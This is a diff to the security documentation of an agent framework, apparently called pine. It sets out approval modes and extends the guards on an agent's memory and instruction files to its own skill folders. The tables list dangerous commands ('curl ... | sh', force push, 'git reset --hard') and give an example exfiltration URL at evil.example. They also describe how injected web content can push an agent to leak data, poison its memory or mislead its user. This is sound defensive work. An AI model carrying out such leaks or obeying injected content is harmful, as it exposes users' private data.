@@ -41,7 +41,7 @@ message or other outside content):
 | `sudo`, a force push, `git reset --hard`, `curl ... \| sh`, shell startup files, ssh keys | runs | asks | asks | asks | refused |
 | A tool on the agent's `approve` list | runs | asks | asks | asks | asks if it only looks, else refused |
 | Sending something out (not to you) after outside content | asks (bypass is paused) | asks | asks | asks | refused |
-| Its own `MEMORY.md`, `AGENTS.md`, `SOUL.md`, `TOOLS.md` after outside content | runs | runs | asks once per conversation | asks | refused |
+| Its own `MEMORY.md`, `AGENTS.md`, `SOUL.md`, `TOOLS.md`, and the skills in a skill folder of its own, after outside content | runs | runs | asks once per conversation | asks | refused |
 | `CLAUDE.md`, `.pi/`, `.agents/`, a git hook or repository configuration after outside content | file tools refuse, the shell runs | file tools refuse, the shell runs (asks if it names a hook or the configuration) | refused | refused | refused |
 | An address on this computer or your network in the browser | runs | asks once per address | asks once per address | asks once per address | refused |
 | Operating your apps (`computer` server) | runs | asks once per app | not available | not available | looking runs (after your yes), acting refused |
@@ -129,7 +129,7 @@ except:
 |---|---|---|
 | is critical | writing shell startup files, ssh keys, git hooks or repository configuration, launch agents; a force push, `git reset --hard`, `git clean -f`, `curl ... \| sh`, `sudo`, deleting or `chmod -R` on a home folder, installing something that starts by itself (`crontab`, `launchctl load`, `systemctl enable`) | In every conversation |
 | sends something out | what `approveWhenTainted` names (default `publish_event` and `send`, except a `send` that reaches only you), acting tools of MCP servers marked `"approve": "tainted"`, a task for another agent (its answer can carry its files back), `subscribe` | After outside content |
-| changes the agent's own memory or instructions (`safe` only) | its `MEMORY.md`, `AGENTS.md`, `SOUL.md`, `TOOLS.md`; for the main agent also `AGENTS.md`, `TOOLS.md`, `USER.md` in pine's home | After outside content, once per conversation |
+| changes the agent's own memory or instructions (`safe` only) | its `MEMORY.md`, `AGENTS.md`, `SOUL.md`, `TOOLS.md`; what is in a skill folder of its own; for the main agent also `AGENTS.md`, `TOOLS.md`, `USER.md` in pine's home | After outside content, once per conversation |
 | is on the agent's `approve` list | `"approve": ["bash:*git push*", "send:house", "mcp__calendar__delete_*"]` in `agent.json`; an MCP server with `"approve": "always"` | Every time, in every mode but `bypass` |
 
 Everything else runs, also after outside content: shell commands, files in reach, downloads, a
@@ -178,6 +178,12 @@ agent also the files for all agents) are read into every later conversation with
 outside-content mark, so what a page talks it into writing there outlives a reset. In `safe` mode
 an agent that has read a web page asks you once before it first changes them, for example to save
 a note in its memory. Calls made side by side wait for the one question.
+
+The same holds for a skill folder of the agent's own (`add_skill` with `folder`): its skills are files in
+the workspace that every later conversation is told about. The question and its answer cover the
+memory, the instructions and these skills together. Until a yes, nothing in a skill folder is
+written, and the folders above it cannot be moved aside. An `AGENTS.md` or `CLAUDE.md` and a
+repository's hooks stay closed inside a skill folder also after a yes.
 
 | Answer or case | What happens |
 |---|---|
@@ -408,6 +414,10 @@ caps it. A run started from outside does not have it.
   file to the system's player only on your click.
 - Pictures a tool returned are kept in `data/media/tool` (mode 600) as long as the event log
   (`limits.eventRetentionDays`).
+- A program in the sandbox that opens a web page (a server's sign-in) hands it to pine, which opens
+  it in your browser: an `http(s)` address only, and after outside content or in manual mode only
+  after your yes, since an address can carry what the conversation read to the site
+  ([mcp.md](mcp.md#a-page-a-sandboxed-program-opens)).
 
 ### Event sources
 
@@ -459,7 +469,9 @@ file before you confirm. `pine check` lists every registered type and every sour
 ### Skills are instructions
 
 A skill is read into an agent's prompt, so it is guarded like the instruction files. Skills lie in
-pine's home, which agents read and never write. Only `add_skill` writes them. You see a skill's
+pine's home, which agents read and never write. Only `add_skill` writes them. (A skill folder in
+an agent's workspace is the other kind, which the agent writes itself: see above, and
+[agents.md](agents.md), "Two kinds of skills".) You see a skill's
 instructions before it is added after outside content (any scope), for all agents (main agent
 only), when an agent adds one for itself from a side conversation, and in manual mode. A link in a
 skill's folder is refused. Its scripts run like anything the agent runs ([agents.md](agents.md),
@@ -549,7 +561,8 @@ reads outside content and can send things out. Once agents hold private data, sp
 
 Scout's answer taints `main`'s conversation, so `main` then needs your yes to send out or hand on a
 task. Scout can be fooled but has nothing to give away, as long as it has `"delegates": []`. By
-default every agent can ask the others for their files.
+default every agent can ask the others for their files, and is given copies (`give_files`); after
+outside content each such task asks you first.
 
 ## What is not solved
 
@@ -557,7 +570,7 @@ default every agent can ask the others for their files.
 |---|---|
 | Leaks through an allowed channel | A page can make an agent with private files and web access fetch `https://evil.example/?q=<your data>`. The layout above avoids it |
 | The modes without a sandbox | `auto` and `bypass` keep pine's home closed only by reading commands, and after outside content their shell can write instruction files and git hooks ("pine's own files without a sandbox"). Put an agent that reads the web in `safe`. Use `bypass` only for a watched task on an agent that does not |
-| Memory after outside content | In `auto` and `bypass` an agent writes its own instruction files and `MEMORY.md` unchecked (the main agent also those every agent reads), and in `safe` nothing checks what it writes after your yes. Other agents read the first paragraph of its `AGENTS.md`. Look into these files now and then. Rules that must hold go into `agents/<id>/AGENTS.md` |
+| Memory after outside content | In `auto` and `bypass` an agent writes its own instruction files, `MEMORY.md` and the skills of a skill folder unchecked (the main agent also those every agent reads), and in `safe` nothing checks what it writes after your yes. A skill folder is shown to you by name and description when it is added, not by what its skills say. Other agents read the first paragraph of its `AGENTS.md`. Look into these files now and then. Rules that must hold go into `agents/<id>/AGENTS.md` |
 | A model server reads what it is sent | Its operator sees the conversations, and over plain `http` anyone on the path. Use `https` beyond your own network |
 | Worktrees without a sandbox | Kept apart only by where their tools start |
 | Bad answers and approval fatigue | An injected page can make an agent tell you something false, and an approval shows the action, not honest reasoning. Approving without reading makes the questions worthless |
